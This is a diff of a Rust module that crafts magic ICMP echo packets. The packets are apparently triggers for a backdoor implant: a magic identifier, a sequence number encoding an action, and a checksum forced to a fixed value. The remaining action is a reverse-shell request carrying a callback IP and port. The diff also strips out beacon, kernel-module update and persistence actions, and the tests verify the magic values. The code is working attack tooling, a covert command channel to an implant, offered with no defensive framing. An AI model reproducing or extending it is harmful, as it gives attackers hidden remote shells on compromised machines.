@@ -3,29 +3,22 @@ use std::time::Duration;
 
 use icmp_socket::{Icmpv4Message, RawSocket4};
 
-pub const TARGET_ICMP_CHECKSUM: u16 = 0x1929;
+pub const TRIGGER_ICMP_MAGIC: u32 = 0x1929_1955;
+pub const TRIGGER_ICMP_CHECKSUM: u16 = (TRIGGER_ICMP_MAGIC >> 16) as u16;
+pub const TRIGGER_ICMP_ID: u16 = TRIGGER_ICMP_MAGIC as u16;
 pub const SEQ_MAGIC: u16 = 0x1400;
 pub const DEFAULT_PORT: u16 = 8081;
-pub const DEFAULT_BEACON_INTERVAL: u16 = 10;
 
 #[repr(u8)]
 #[derive(Copy, Clone, Debug, PartialEq, Eq)]
 pub enum ActionKind {
     RevShell = 0x01,
-    BeaconStart = 0x02,
-    UpdateLkm = 0x03,
-    Persistence = 0x04,
-    Test = 0x05,
 }
 
 impl ActionKind {
     pub const fn from_code(code: u8) -> Option<Self> {
         match code {
             0x01 => Some(Self::RevShell),
-            0x02 => Some(Self::BeaconStart),
-            0x03 => Some(Self::UpdateLkm),
-            0x04 => Some(Self::Persistence),
-            0x05 => Some(Self::Test),
             _ => None,
         }
     }
@@ -73,12 +66,37 @@ pub fn patch_word(sum: u64, target: u16) -> u16 {
     ((desired + modulus - (s % modulus)) % modulus) as u16
 }
 
-pub fn build_identifier(seq: u16, payload: &[u8], target: u16) -> u16 {
+fn header(seq: u16) -> [u8; 8] {
+    let mut h = [8, 0, 0, 0, 0, 0, 0, 0];
+    h[4..6].copy_from_slice(&TRIGGER_ICMP_ID.to_be_bytes());
+    h[6..8].copy_from_slice(&seq.to_be_bytes());
+    h
+}
+
+pub fn checksum_pad(seq: u16, payload: &[u8]) -> [u8; 2] {
+    let h = header(seq);
     let mut msg = Vec::with_capacity(8 + payload.len());
-    msg.extend_from_slice(&[8, 0, 0, 0, 0, 0]);
-    msg.extend_from_slice(&seq.to_be_bytes());
+    msg.extend_from_slice(&h);
     msg.extend_from_slice(payload);
-    patch_word(sum_words(&msg), target)
+    let w = patch_word(sum_words(&msg), TRIGGER_ICMP_CHECKSUM);
+    if msg.len() % 2 == 0 {
+        w.to_be_bytes()
+    } else {
+        w.to_le_bytes()
+    }
+}
+
+pub fn wire_message(seq: u16, payload: &[u8]) -> Vec<u8> {
+    let pad = checksum_pad(seq, payload);
+    let mut data = payload.to_vec();
+    data.extend_from_slice(&pad);
+    let h = header(seq);
+    let mut msg = Vec::with_capacity(8 + data.len());
+    msg.extend_from_slice(&h);
+    msg.extend_from_slice(&data);
+    let c = icmp_checksum(&msg);
+    msg[2..4].copy_from_slice(&c.to_be_bytes());
+    msg
 }
 
 pub fn revshell_payload(ip: Ipv4Addr, port: u16) -> Vec<u8> {
@@ -87,24 +105,19 @@ pub fn revshell_payload(ip: Ipv4Addr, port: u16) -> Vec<u8> {
     data
 }
 
-pub fn beacon_payload(ip: Ipv4Addr, port: u16, interval: u16) -> Vec<u8> {
-    let mut data = ip.octets().to_vec();
-    data.extend_from_slice(&port.to_be_bytes());
-    data.extend_from_slice(&interval.to_be_bytes());
-    data
-}
-
 pub fn send_trigger(dst: Ipv4Addr, action: ActionKind, payload: &[u8]) -> std::io::Result<()> {
     let seq = SEQ_MAGIC | action.code() as u16;
-    let ident = build_identifier(seq, payload, TARGET_ICMP_CHECKSUM);
+    let pad = checksum_pad(seq, payload);
+    let mut data = payload.to_vec();
+    data.extend_from_slice(&pad);
 
-    let msg = Icmpv4Message::echo_request(ident, seq, payload.to_vec());
+    let msg = Icmpv4Message::echo_request(TRIGGER_ICMP_ID, seq, data);
     let mut socket = RawSocket4::open()?;
     socket.set_read_timeout(Some(Duration::from_millis(500)))?;
     socket.send_to(dst, &msg)?;
 
     if let Ok((Icmpv4Message::EchoReply { identifier, sequence, .. }, from)) = socket.recv_from() {
-        if identifier == ident && sequence == seq {
+        if identifier == TRIGGER_ICMP_ID && sequence == seq {
             println!("reply from {} id={:#x} seq={:#x}", from, identifier, sequence);
         }
     }
@@ -115,44 +128,43 @@ pub fn send_trigger(dst: Ipv4Addr, action: ActionKind, payload: &[u8]) -> std::i
 mod tests {
     use super::*;
 
-    fn message(seq: u16, ident: u16, payload: &[u8]) -> Vec<u8> {
-        let mut msg = vec![8, 0, 0, 0];
-        msg.extend_from_slice(&ident.to_be_bytes());
-        msg.extend_from_slice(&seq.to_be_bytes());
-        msg.extend_from_slice(payload);
-        msg
+    fn magic(msg: &[u8]) -> u32 {
+        u32::from_be_bytes([msg[2], msg[3], msg[4], msg[5]])
     }
 
     #[test]
-    fn identifier_hits_target_checksum() {
+    fn magic_and_pad_hit_target() {
         for seq in [0x1401u16, 0x1405, 0x14ff] {
-            let payload = b"hello-action";
-            let ident = build_identifier(seq, payload, TARGET_ICMP_CHECKSUM);
-            let msg = message(seq, ident, payload);
-            assert_eq!(icmp_checksum(&msg), TARGET_ICMP_CHECKSUM);
+            for payload in [&b""[..], b"a", b"ab", b"ab\x00\x00", b"hello-action", b"\xff\xff\xff"] {
+                let msg = wire_message(seq, payload);
+                assert_eq!(magic(&msg), TRIGGER_ICMP_MAGIC);
+                assert_eq!(&msg[6..8], &seq.to_be_bytes());
+                let mut zero = msg.clone();
+                zero[2] = 0;
+                zero[3] = 0;
+                assert_eq!(icmp_checksum(&zero), TRIGGER_ICMP_CHECKSUM);
+                assert_eq!(msg.len(), 8 + payload.len() + 2);
+            }
         }
     }
 
     #[test]
     fn known_echo_checksum() {
-        let msg = message(1, 1, &[]);
-        assert_eq!(icmp_checksum(&msg), 0xf7fd);
+        let mut msg = vec![8, 0, 0, 0, 0, 1, 0, 1];
+        let c = icmp_checksum(&msg);
+        msg[2..4].copy_from_slice(&c.to_be_bytes());
+        assert_eq!(c, 0xf7fd);
+        assert_eq!(icmp_checksum(&msg), 0);
     }
 
     #[test]
     fn action_codes_roundtrip() {
-        for kind in [
-            ActionKind::RevShell,
-            ActionKind::BeaconStart,
-            ActionKind::UpdateLkm,
-            ActionKind::Persistence,
-            ActionKind::Test,
-        ] {
-            assert_eq!(ActionKind::from_code(kind.code()), Some(kind));
-            let seq = SEQ_MAGIC | kind.code() as u16;
-            assert_eq!(ActionKind::from_seq(seq), Some(kind));
+        assert_eq!(ActionKind::from_code(0x01), Some(ActionKind::RevShell));
+        assert_eq!(ActionKind::RevShell.code(), 0x01);
+        assert_eq!(ActionKind::from_seq(0x1401), Some(ActionKind::RevShell));
+        for code in [0x02, 0x03, 0x04, 0x05, 0x06] {
+            assert_eq!(ActionKind::from_code(code), None);
         }
-        assert_eq!(ActionKind::from_code(0x06), None);
         assert_eq!(ActionKind::from_seq(0x1501), None);
     }
 }
